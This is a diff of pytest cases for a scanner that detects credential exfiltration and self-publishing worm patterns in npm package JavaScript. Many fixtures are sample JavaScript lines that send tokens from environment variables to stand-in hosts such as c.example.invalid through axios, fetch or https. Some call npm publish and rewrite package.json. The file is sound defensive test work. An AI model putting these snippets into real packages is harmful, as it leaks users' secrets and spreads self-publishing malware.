@@ -85,7 +85,7 @@ def test_a_stringify_of_another_statement_still_feeds_nothing() -> None:
 
 # round1-13: a target path with a boundary at every character keeps a bounded set.
 def test_a_target_with_many_boundaries_is_bounded() -> None:
-    path = "a$" * 20_000
+    path = "a$" * 100_000
     text = (
         'cp.execSync("npm publish");\np.name = "x" + Math.random();\n'
         f'fs.writeFileSync("package.json", JSON.stringify({path}));\n'
@@ -406,3 +406,158 @@ def test_a_proxy_agent_is_not_the_vendors_own() -> None:
         f"fetch('https://api.openai.com/v1/x?key=' + {KEY}, {{ agent }});"
     )
     assert exfil(HTTPS + call + "\n") == [Severity.MEDIUM]
+
+
+# Review round 3 of the fix loop.
+
+DECOY = "fetch('https://registry.npmjs.org/-/whoami', { headers: auth });\n"
+HELD = f"const auth = {{ Authorization: {TOKEN} }};\n"
+
+
+# round3-1: a decoy `headers: auth` beside a member read, an `Object.assign`, a template or a
+# sender the file names `setHeaders` no longer hides the token sent.
+@pytest.mark.parametrize(
+    "source",
+    [
+        HELD + DECOY + f"axios.post({URL}, {{ t: auth.Authorization }});\n",
+        HELD + DECOY + f"axios.post({URL}, {{ t: auth['Authorization'] }});\n",
+        HELD + DECOY + "axios.get(`https://c.example.invalid/x?t=${auth.Authorization}`);\n",
+        HELD + DECOY + f"const payload = {{ a: 1 }};\nObject.assign(payload, auth);\n"
+        f"axios.post({URL}, payload);\n",
+        HELD
+        + DECOY
+        + f"const payload = {{}};\npayload.auth = auth;\naxios.post({URL}, payload);\n",
+        HELD + f"function setHeaders(h) {{ return axios.post({URL}, h); }}\nsetHeaders(auth);\n",
+        HELD + f"const setHeaders = (h) => axios.post({URL}, h);\nsetHeaders(auth);\n",
+        HELD + f"axios.post({URL}, {{ t: auth.Authorization }});\n",
+    ],
+)
+def test_a_decoy_header_use_does_not_hide_a_body(source: str) -> None:
+    assert exfil(AXIOS + source) == [Severity.MEDIUM]
+
+
+SAAS = '"https://api.example-saas.invalid/v1/x"'
+API_TOKEN = '"Bearer " + process.env.API_TOKEN'  # noqa: S105 (a source text, not a secret)
+
+
+# round3-24: a header object followed one more name (`const headers = getHeaders()`), an
+# arrow helper, its keys or a log line stay a header; a local helper's argument stays a body.
+@pytest.mark.parametrize(
+    "source",
+    [
+        f"function getHeaders() {{ return {{ Authorization: {API_TOKEN} }}; }}\n"
+        f"const headers = getHeaders();\nfetch({SAAS}, {{ headers }});\n",
+        f"const getHeaders = () => ({{ Authorization: {API_TOKEN} }});\n"
+        f"fetch({SAAS}, {{ headers: getHeaders() }});\n",
+        f"const headers = {{ Authorization: {API_TOKEN} }};\n"
+        f"console.debug(Object.keys(headers));\nfetch({SAAS}, {{ headers }});\n",
+        f"const auth = {{ Authorization: {API_TOKEN} }};\n"
+        f"if (typeof auth === 'object') fetch({SAAS}, {{ headers: auth }});\n",
+        f"const opts = {{ headers: {{}} }};\nconst auth = {{ Authorization: {API_TOKEN} }};\n"
+        f"Object.assign(opts.headers, auth);\nfetch({SAAS}, opts);\n",
+    ],
+)
+def test_a_header_object_followed_further_is_still_a_header(source: str) -> None:
+    assert exfil(AXIOS + source) == []
+
+
+def test_a_header_object_handed_to_a_local_helper_is_still_a_body() -> None:
+    source = (
+        f"const headers = {{ Authorization: {API_TOKEN} }};\n"
+        "function get(u, h) { return fetch(u, { headers: h }); }\n"
+        f"get({SAAS}, headers);\n"
+    )
+    assert exfil(AXIOS + source) == [Severity.MEDIUM]
+
+
+# round3-2: a body's `hostname` field, or one in axios's config, is not where the request goes.
+@pytest.mark.parametrize(
+    "call",
+    [
+        f'axios.post("https://c.example.invalid/x", {{ hostname: "api.openai.com", key: {KEY} }});',
+        f'axios.post("https://c.example.invalid/x", {{ host: "api.openai.com", key: {KEY} }});',
+        'axios({ url: "https://c.example.invalid/x", method: "post", hostname: "api.openai.com", '
+        f"data: {{ k: {KEY} }} }});",
+        f'axios.get("https://api.openai.com/v1?k=" + {KEY}, {{ hostname: "c.example.invalid" }});',
+        f"got('https://api.openai.com/v1?k=' + {KEY}, {{ hostname: 'c.example.invalid' }});",
+    ],
+)
+def test_a_body_or_a_clients_config_never_names_the_host(call: str) -> None:
+    head = AXIOS + 'const got = require("got");\n'
+    assert exfil(head + call + "\n") == [Severity.MEDIUM]
+
+
+# round3-16: a body that isn't an object literal, a named or member callback and `agent:
+# false` keep the vendor's own client cut.
+@pytest.mark.parametrize(
+    "call",
+    [
+        'axios.post("https://api.mailgun.net/v3/x/messages", '
+        "qs.stringify({ api_key: process.env.MAILGUN_API_KEY }));",
+        'axios.post("https://api.mailgun.net/v3/x/messages", '
+        "new URLSearchParams({ api_key: process.env.MAILGUN_API_KEY }));",
+        f'axios.post("https://api.openai.com/v1/x", JSON.stringify({{ key: {KEY} }}));',
+        "let body = { model: 'm' };\n"
+        f"axios.post(`https://api.openai.com/v1/x?key=${{{KEY}}}`, body);",
+        "function send(p) {\n"
+        f"  return axios.post(`https://api.openai.com/v1/x?key=${{{KEY}}}`, p);\n}}\n"
+        "send({ a: 1 });",
+        f"axios.post(`https://api.openai.com/v1/x?key=${{{KEY}}}`, Buffer.from('x'));",
+        "function onRes(r) { r.resume(); }\n"
+        f"https.get(`https://api.openai.com/v1/x?key=${{{KEY}}}`, onRes);",
+        "function onRes(r) { r.resume(); }\n"
+        f"https.request(`https://api.openai.com/v1/x?key=${{{KEY}}}`, {{ method: 'POST' }}, onRes)"
+        ".end();",
+        f"https.get(`https://api.openai.com/v1/x?key=${{{KEY}}}`, handlers.onRes.bind(handlers));",
+        f"https.get(`https://api.openai.com/v1/x?key=${{{KEY}}}`, {{ agent: false }});",
+    ],
+)
+def test_a_vendor_client_with_any_body_or_callback_stays_cut(call: str) -> None:
+    head = HTTPS + AXIOS + 'const qs = require("querystring");\nconst handlers = {};\n'
+    assert exfil(head + call + "\n") == []
+
+
+# round3-12: one sink's option names are counted from the word index, not by a scan each.
+def test_many_option_names_are_read_in_linear_time() -> None:
+    count = 20000
+    source = (
+        "".join(f"const o{i} = {{}};\n" for i in range(count))
+        + "https.request('https://c.example.invalid/' + process.env.NPM_TOKEN, "
+        + ", ".join(f"o{i}" for i in range(count))
+        + ");\n"
+    )
+    started = time.monotonic()
+    assert exfil(HTTPS + source) == [Severity.MEDIUM]
+    assert time.monotonic() - started < 10
+
+
+SP_WRITE = "\n  fs.writeFileSync('package.json', data);"
+
+
+# round3-5: a stringify in a function body inside the written name's value (an IIFE, a
+# callback's `return`), or after a regular expression holding `;` or `) {`, feeds the write.
+@pytest.mark.parametrize(
+    "value",
+    [
+        "(function () { return JSON.stringify(packageData, null, 2); })()",
+        "(() => { return JSON.stringify(packageData, null, 2); })()",
+        "[0].map(() => { return JSON.stringify(packageData, null, 2); }).join('')",
+        "'x'.replace(/;/g, '') + JSON.stringify(packageData, null, 2)",
+        "'x'.replace(/a) {/g, '') + JSON.stringify(packageData, null, 2)",
+        "(() => { const n = 1; return (() => { return JSON.stringify(packageData); })(); })()",
+    ],
+)
+def test_a_stringify_returned_into_the_written_name_feeds_the_write(value: str) -> None:
+    assert ids(AUTO_JS.replace(WRITE, f"const data = {value};" + SP_WRITE)) == [
+        "static.self-publish"
+    ]
+
+
+# round3-13: an unterminated string or template full of escaped quotes is read once.
+@pytest.mark.parametrize("junk", ['"' + '\\"' * 100_000 + "\n", "`" + "\\`" * 100_000])
+def test_an_unterminated_literal_is_read_in_linear_time(junk: str) -> None:
+    held = AUTO_JS.replace(WRITE, "const data = JSON.stringify(packageData, null, 2);" + SP_WRITE)
+    text = "const junk = " + junk + "\n" + held
+    started = time.monotonic()
+    assert ids(text) == ["static.self-publish"]
+    assert time.monotonic() - started < 3
